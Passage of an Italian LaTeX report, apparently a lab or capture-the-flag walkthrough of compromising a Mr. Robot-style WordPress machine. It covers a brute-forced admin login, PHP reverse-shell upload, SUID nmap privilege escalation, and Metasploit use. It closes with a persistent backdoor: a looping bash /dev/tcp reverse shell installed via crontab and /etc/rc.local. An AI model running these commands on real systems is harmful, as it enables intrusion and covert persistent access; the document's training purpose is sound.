+    \item \textbf{http-post-form} Il metodo con il quale stiamo eseguendo il bruteforce, in questo caso, una richiesta POST
+\end{itemize}
+
+\begin{figure} [H]
+    \centering
+    \includegraphics[scale=0.75]{img/hydra_pass.png}
+    \caption{Password ottenuta dal comando hydra}
+    \label{fig:hydra_res}
+\end{figure}
+
+Come possiamo notare da \autoref{fig:hydra_res}, siamo riusciti ad ottenere le credenziali. Ora possiamo sfruttare l'amministratore di WordPress per ottenere una shell sul server web. Per questo utilizzeremo l'accesso diretto a WordPress con le credenziali ottenute e sfrutteremo una shell pre-compilata da kali appositamente per una reverse-shell. In ordine eseguiamo:
+
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.75]{img/locate_php-re.png}
+    \caption{copia e creazione della shell}
+    \label{fig:locatephp}
+\end{figure}
+Una volta creata la copia della shell esistente - come mostrato in \autoref{fig:locatephp} - modifichiamo i campi che ci interessano inserendo come host remoto 10.0.2.5 ricordando il nostro ip (10.0.2.4) e la porta, che in questo caso è stata scelta la 4444.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/php-reverse-shell.png}
+    \caption{inserimento dei dati nella shell}
+    \label{fig:phprev}
+\end{figure}
+A questo punto eseguiamo l'accesso a Wordpress con le credenziali ottenute precedentemente (elliot:ER28-0652) e importiamo la nostra shell 
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.4]{img/404template_shell.png}
+    \caption{inserimento della shell in worpress}
+    \label{fig:404shell}
+\end{figure}
+Dopodichè ci mettiamo in ascolto sulla porta 4444 e avviamo una qualunque pagina di 10.0.2.5 tramite il seguente comando:
+\begin{lstlisting}[language=bash]
+    #nc -nvlp 4444
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/nc-nvlp4444.png}
+    \caption{Ascolto alla porta 4444}
+    \label{fig:nc4444}
+\end{figure}
+Come possiamo notare dal risultato mostrato in \autoref{fig:nc4444}, è stata avviara una shell una volta eseguita la ricerca 10.0.2.5/hi. 
+\\
+ Quindi, da qui l'obiettivo è cercare di estrarre ulteriori informazioni.
+
+\begin{figure}[H]
+    \centering    
+    \includegraphics[scale=0.5]{img/shell-rev.png}
+    \caption{Ricerca di informazioni}
+    \label{fig:shell_rev}
+\end{figure}
+Entrato nella directory home, è stata trovata una nuova cartella nominata robot. Aprendo la cartella sono stati trovati due file,di cui uno contenente delle credenziali ed altro con accesso negato.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.75]{img/chiave2.png}
+    \caption{Credenziali ottenute con pawwrod hashata}
+    \label{fig:chiave2}
+\end{figure}
+Data la chiave cifrata in hash mostrata in \autoref{fig:chiave2}, è stato fatto un check sul tipo di hash, per aver maggiore conferma.
+Infatti, utilizzando il tool hash-identifier è possibile individuare il possibile tipo di hash relativo alle password.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/hash-id.png}
+    \caption{identificazione del tipo di hash}
+    \label{fig:hash-id}
+\end{figure}
+
+Da tale risultato si cerca di determinare i possibili hashs: MD5 e Domain Cached Credentials - MD4 (MD4 ((\$pass)).(strtolower (\$username))).
+Confermato l'hash (\autoref{fig:hash-id}) si è passato a svolgere il lavoro di privilage escalation.
+
+
+\section{Post Exploitation}
+In questo capitolo sfrutteremo altre vulnerabilità del sistema al fine di ottenere un controllo completo della macchina target, a partire dalle shell ottenute nella fase precedente che garantiscono solo un accesso parziale e limitato al sistema.
+
+\subsection{Privilage escalation}
+Una volta che abbiamo ottenuto informazioni - come mostrato nel capitolo precedentemente - ci si è rivolti al sito web crackstation per decifrare l'hash della password.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.35]{img/crackstation.png}
+    \caption{Decifratura dell'hash}
+    \label{fig:crackstation}
+\end{figure}
+La \autoref{fig:crackstation} ci mostra la password in chiaro. Da qui, proviamo ad accedere all'account dell'utente robot.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=1.3]{img/su_robot.png}
+    \caption{Tentato accesso all'account robot}
+    \label{fig:su_robot}
+\end{figure}
+il nostro tentativo è fallito, come mostrato in \autoref{fig:su_robot}. A questo punto generiamo una shell bash con Python eseguendo il comando
+\begin{lstlisting}[language=bash]
+    #python -c 'import pty;pty.spawn("/bin/bash")'
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=1.3]{img/binbash.png}
+    \caption{Generazione della shell bash}
+    \label{fig:binbash}
+\end{figure}
+Una volta generata la bash (\autoref{fig:binbash}) eseguiamo il seguente comando per accedere all'utente robot: 
+\begin{lstlisting}[language=bash]
+    #su robot
+\end{lstlisting}
+ed il comando
+\begin{lstlisting}
+    #cat cat key-2-of-3.txt 
+\end{lstlisting}
+per leggere il contenuto del file testuale key-2-of-3.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.8]{img/catkey2.png}
+    \caption{Comandi di accesso a rotob e lettura chiave 2}
+    \label{fig:key2}
+\end{figure}
+
+ottenuta la seconda chiave (\autoref{fig:key2}), verrà utilizzato il seguente comando per verificare la presenza di binari con il bit SUID vulnerabile impostato:
+
+\begin{lstlisting}[language=bash]
+    #find / -perm -4000 -type f 2>/dev/null
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/find_perm.png}
+    \caption{Esecuzione del comando find}
+    \label{fig:findperm}
+\end{figure}
+ Tramite il comando eseguito, possiamo verificare la presenza di file binari in grado di eseguire comandi come proprietario.
+ \\
+ Un'alternativa potrebbe essere quella di usare \textbf{Meterpreter}
+\subsection*{Meterpreter}
+Meterpreter è un payload di attacco sviluppato per il framework Metasploit, progettato per fornire una shell interattiva all'attaccante, consentendogli di esplorare il sistema bersaglio e eseguire comandi.
+Per eseguirlo, viene utilizzato il seguente comando:
+\begin{lstlisting}[language=bash]
+    #msfconsole
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/msfconsole.png}
+    \caption{msfconsole}
+    \label{fig:msfconsole}
+\end{figure}
+Una volta avviato meterpreter continuiamo mostrando le possibili operazioni e le modifichiamo. Per eseguire ciò vengono usati i seguenti comandi:
+\begin{lstlisting}[language=bash]
+    #use exploit/...
+    #set RHOST 10.0.2.5
+    #set WPCHECK false
+    #exploit
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/set_variabili.png}
+    \caption{set delle variabili}
+\end{figure}
+
+A questo punto si esegue la shell col comando \textbf{shell}.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.7]{img/meterpreter_shell.png}
+    \caption{shell}
+    \label{fig:shell}
+\end{figure}
+
+Ottenuta la shell, l'obiettivo diviene ottenere maggiori informazioni ed eseguire gli accessi.
+Per una questione di ripetitività, alcuni step vengono saltati.
+
+All'interno risultato ottenuto in \autoref{fig:findperm}, nmap suscita particolare attenzione in quanto è di proprietà di root e sappiamo che nmap ha una modalità interattiva.
+
+L'uso di \textbf{nmap --interactive} seguito da \textbf{!sh} fornisce una shell privilegiata.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.8]{img/nmap-interactive.png}
+    \caption{nmap --interactive}
+    \label{fig:nmapint}
+\end{figure}
+
+Attraverso l'esecuzione del comando esposto in \autoref{fig:nmapint}, si è raggiunto l'accesso root, confermando la completa compromissione del sistema e quindi dell'ambiente target.
+
+\section{Mantaining access}
+%Dopo aver effettuato privilege escalation sulla macchina target, potrebbe essere necessario creare un meccanismo che permetta di mantenere l'accesso a tale macchina. 
+%Nel nostro caso abbiamo stabilito la nostra shell inserendola all'interno della pagina WordPress, come mostrato in \autoref{fig:404shell}
+%Il metodo efficace e largamente utilizzato per garantire questa persistenza è l'installazione di una web backdoor, tramite l'inserimento di un file PHP nel sito web WordPress ospitato sulla macchina. Questo lavoro è stato eseguito nel capitolo precedente.
+%\section{Conclusione}
+%Il lavoro condotto sulla macchina target 10.0.2.5 ha permesso di mappare in dettaglio le vulnerabilità presenti e di sfruttarle per ottenere un accesso  completo al sistema. Attraverso un attacco mirato, sono state individuate credenziali WordPress valide e utilizzato tecniche di exploitation manuali e automatiche, tra cui l'upload di una reverse shell PHP e l'uso di moduli Metasploit.
+%
+%Il test ha messo in luce come una combinazione di vulnerabilità a diversi livelli può portare a un completo compromesso dell'ambiente target. 
+%Si consiglia - pertanto - di applicare le best practice di sicurezza, quali:
+%\begin{itemize}
+%    \item aggiornamenti regolari
+%    \item limitazione delle autorizzazioni a privilegi minimi
+%    \item monitoraggio delle attività 
+%    \item scansioni di sicurezza continue.
+%\end{itemize}
+%Si afferma che il lavoro svolto ha fornito una panoramica chiara delle criticità esistenti e ha offerto indicazioni precise per la gestione del rischio, rappresentando un valido strumento per migliorare la postura di sicurezza della macchina target analizzata.
+
+Dopo aver ottenuto l'accesso root alla macchina target, è fondamentale assicurarsi di mantenere il controllo dell'ambiente compromesso per poter effettuare ulteriori analisi o interventi.
+
+\subsection{Installazione di una backdoor persistente}
+
+Per mantenere l'accesso, si procede con l'installazione di una backdoor persistente. Un metodo comune è creare uno script o un servizio che consenta la connessione remota automatica all'avvio del sistema.
+
+\begin{lstlisting}
+echo '#!/bin/bash
+while true; do
+  bash -i >& /dev/tcp/10.0.2.4/4444 0>&1
+  sleep 60
+done' > /tmp/reverse.sh
+chmod +x /tmp/reverse.sh
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/revshell_script.png}
+    \caption{}
+    \label{fig:crontab_persistence}
+\end{figure}
+
+Successivamente, questo script può essere inserito in crontab per essere eseguito periodicamente o all'avvio.
+
+\begin{lstlisting}
+(crontab -l 2>/dev/null; echo "@reboot /tmp/reverse.sh") | crontab -
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/crontab_script.png}
+    \caption{Creazione, aggiunta dello script e mantenimento accesso in crontab}
+    \label{fig:crontab_persistence}
+\end{figure}
+
+Si possono modificare file di configurazione, come \texttt{/etc/rc.local} o profili di shell, per eseguire automaticamente comandi di accesso o attivazione backdoor.
+\begin{lstlisting}
+echo "/tmp/reverse.sh &" >> /etc/rc.local
+\end{lstlisting}
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/rc_local_modification.png}
+    \caption{Modifica di /etc/rc.local per eseguire la shell persistente all'avvio}
+    \label{fig:rc_local_modification}
+\end{figure}
+Queste operazioni assicurano il mantenimento dell'accesso anche in caso di reboot o tentativi di rimozione di sessioni attive.
